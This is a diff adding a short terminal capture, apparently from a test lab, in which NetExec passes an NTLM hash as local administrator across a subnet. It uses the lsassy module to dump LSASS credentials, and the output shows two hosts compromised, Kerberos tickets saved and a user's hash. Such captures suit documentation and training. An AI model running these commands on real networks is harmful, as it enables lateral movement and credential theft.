@@ -1,0 +1,10 @@
+└─# nxc smb 192.168.122.0/24 -u administrator -H aad3b435b51404eeaad3b435b51404ee:c718f548c75062ada93250db208d3178 --local-auth -M lsassy
+SMB         192.168.122.75  445    EVILCORP-DC      [*] Windows Server 2022 Build 20348 x64 (name:EVILCORP-DC) (domain:EVILCORP-DC) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         192.168.122.75  445    EVILCORP-DC      [-] EVILCORP-DC\administrator:c718f548c75062ada93250db208d3178 STATUS_LOGON_FAILURE 
+SMB         192.168.122.244 445    ELLIOTA          [*] Windows 10 / Server 2019 Build 19041 x64 (name:ELLIOTA) (domain:ELLIOTA) (signing:True) (SMBv1:None)
+SMB         192.168.122.172 445    DARLENEA         [*] Windows 10 / Server 2019 Build 19041 x64 (name:DARLENEA) (domain:DARLENEA) (signing:True) (SMBv1:None)
+SMB         192.168.122.244 445    ELLIOTA          [+] ELLIOTA\administrator:c718f548c75062ada93250db208d3178 (Pwn3d!)
+SMB         192.168.122.172 445    DARLENEA         [+] DARLENEA\administrator:c718f548c75062ada93250db208d3178 (Pwn3d!)
+LSASSY      192.168.122.244 445    ELLIOTA          Saved 13 Kerberos ticket(s) to /root/.nxc/modules/lsassy
+LSASSY      192.168.122.244 445    ELLIOTA          ECORP\EAlderson bec138586ec9507ce8a6b2ed6f988103
+Running nxc against 256 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━╸ 100% 0:00:01
